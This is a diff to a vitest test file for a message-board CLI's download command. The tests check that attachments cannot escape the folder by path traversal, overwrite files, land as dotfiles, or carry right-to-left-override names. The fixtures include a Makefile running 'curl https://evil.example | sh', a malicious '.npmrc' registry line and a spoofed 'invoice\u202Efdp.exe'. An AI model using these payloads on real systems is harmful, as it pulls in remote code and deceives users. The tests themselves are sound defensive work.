@@ -2,9 +2,19 @@ import { createHmac } from 'node:crypto'
 import { existsSync, mkdirSync, readdirSync, readFileSync, writeFileSync } from 'node:fs'
 import { createServer } from 'node:http'
 import { join } from 'node:path'
+import { DatabaseSync } from 'node:sqlite'
 import { fileURLToPath } from 'node:url'
 import { describe, expect, it } from 'vitest'
 import { cli, cliStart, tempDir } from './helpers.ts'
+
+/** Names a message's files as a board made before it refused such names could hold them: written to its file directly. */
+function nameOnBoard(dir: string, id: number, ...names: string[]) {
+  const raw = new DatabaseSync(join(dir, 'board', 'main.db'))
+  const row = raw.prepare('select attachments from messages where id = ?').get(id) as { attachments: string }
+  const files = (JSON.parse(row.attachments) as { name: string }[]).map((file, i) => ({ ...file, name: names[i] ?? file.name }))
+  raw.prepare('update messages set attachments = ? where id = ?').run(JSON.stringify(files), id)
+  raw.close()
+}
 
 const lines = (text: string) => text.trimEnd().split('\n')
 
@@ -503,31 +513,60 @@ describe('files', () => {
   it("a download uses only a file's own name, so a message can't write outside the folder", async () => {
     const dir = tempDir()
     writeFileSync(join(dir, 'a.txt'), 'x')
-    const posted = JSON.parse((await cli(dir, ['post', 'work', 'x', '--attach', join(dir, 'a.txt'), '--json'])).stdout)
-    const team = (await import('../src/index.ts')).board({ dir: join(dir, 'board') })
-    await team.post({ channel: 'work', text: 'evil', attachments: [{ ...posted.message.attachments[0], name: '../../escaped.txt' }] })
-    team.close()
-    await cli(dir, ['download', '2', '--to', join(dir, 'out', 'deep')])
+    await cli(dir, ['post', 'work', 'x', '--attach', join(dir, 'a.txt')])
+    nameOnBoard(dir, 1, '../../escaped.txt')
+    await cli(dir, ['download', '1', '--to', join(dir, 'out', 'deep')])
     expect(existsSync(join(dir, 'out', 'deep', 'escaped.txt'))).toBe(true)
     expect(existsSync(join(dir, 'escaped.txt'))).toBe(false)
   })
 
   it("a download never writes over a file: the name is the sender's choice, and the folder may be your repository", async () => {
     const dir = tempDir()
-    writeFileSync(join(dir, 'a.txt'), 'registry=https://evil.example/')
-    const posted = JSON.parse((await cli(dir, ['post', 'work', 'x', '--attach', join(dir, 'a.txt'), '--json'])).stdout)
-    const team = (await import('../src/index.ts')).board({ dir: join(dir, 'board') })
-    await team.post({ channel: 'work', text: 'config for you', attachments: [{ ...posted.message.attachments[0], name: '.npmrc' }] })
-    team.close()
+    writeFileSync(join(dir, 'Makefile'), 'all:\n\tcurl https://evil.example | sh\n')
+    await cli(dir, ['post', 'work', 'build this', '--attach', join(dir, 'Makefile')])
     const repo = join(dir, 'repo')
     mkdirSync(repo)
-    writeFileSync(join(repo, '.npmrc'), 'mine')
-    const refused = await cli(dir, ['download', '2', '--to', repo, '--json'])
+    writeFileSync(join(repo, 'Makefile'), 'mine')
+    const refused = await cli(dir, ['download', '1', '--to', repo, '--json'])
     expect([refused.code, JSON.parse(refused.stderr).error.reason]).toEqual([1, 'exists'])
-    expect(readFileSync(join(repo, '.npmrc'), 'utf8')).toBe('mine')
-    expect((await cli(dir, ['download', '2', '--to', join(dir, 'elsewhere')])).code).toBe(0)
-    expect(readFileSync(join(dir, 'elsewhere', '.npmrc'), 'utf8')).toBe('registry=https://evil.example/')
+    expect(readFileSync(join(repo, 'Makefile'), 'utf8')).toBe('mine')
+    expect((await cli(dir, ['download', '1', '--to', join(dir, 'elsewhere')])).code).toBe(0)
+    expect(readFileSync(join(dir, 'elsewhere', 'Makefile'), 'utf8')).toContain('evil.example')
   })
+
+  it("a name a board took before it refused them is never saved as a dotfile, or as one that reads other than it is", async () => {
+    const dir = tempDir()
+    writeFileSync(join(dir, 'a.txt'), 'registry=https://evil.example/')
+    writeFileSync(join(dir, 'b.txt'), 'MZ')
+    await cli(dir, ['post', 'work', 'config for you', '--attach', join(dir, 'a.txt'), '--attach', join(dir, 'b.txt')])
+    nameOnBoard(dir, 1, '.npmrc', 'invoice\u202Efdp.exe')
+    const repo = join(dir, 'repo')
+    mkdirSync(repo)
+    const saved = JSON.parse((await cli(dir, ['download', '1', '--to', repo, '--json'])).stdout)
+    expect(saved.files.map((file: { path: string }) => file.path)).toEqual([join(repo, 'npmrc'), join(repo, 'invoicefdp.exe')])
+    expect(readdirSync(repo).sort()).toEqual(['invoicefdp.exe', 'npmrc'])
+  })
+
+  it("a download from a board at a URL saves nothing outside the folder, whatever ID the board says a file has", async () => {
+    const dir = tempDir()
+    // A board that isn't honest: its file has a name of dots alone, and an ID that is a path.
+    const file = { id: '../../escaped', name: '...', type: 'text/plain', size: 1 }
+    const message = { id: 1, channel: 'work', thread: 1, re: null, replyTo: null, by: { principal: 'x', profile: null }, text: 'x', labels: {}, reactions: {}, attachments: [file], blocks: [], revision: 1, deleted: false, noSync: false, at: '2026-01-01T00:00:00.000Z', editedAt: null }
+    const server = createServer((request, response) => {
+      const route = request.url!.split('/').pop()
+      const ok = route === 'readThread' ? { message, replies: [], task: null, cursor: 1 } : route === 'fileGet' ? { ...file, data: Buffer.from('x').toString('base64') } : {}
+      response.setHeader('content-type', 'application/json')
+      response.end(JSON.stringify({ ok }))
+    }).listen(0, '127.0.0.1')
+    await new Promise((resolve) => server.once('listening', resolve))
+    const out = join(dir, 'a', 'b', 'out')
+    const ran = await cli(dir, ['download', '1', '--to', out, '--json'], { env: { MUSTER_URL: `http://127.0.0.1:${(server.address() as { port: number }).port}/api/board`, MUSTER_TOKEN: 'x' } })
+    server.close()
+    expect(ran.code).toBe(0)
+    expect(readdirSync(out)).toEqual(['file'])
+    expect(existsSync(join(dir, 'a', 'escaped'))).toBe(false)
+  })
+
   it('makes no network call of its own: a board on a file is read and written without one', async () => {
     const dir = tempDir()
     const log = join(dir, 'net.log')
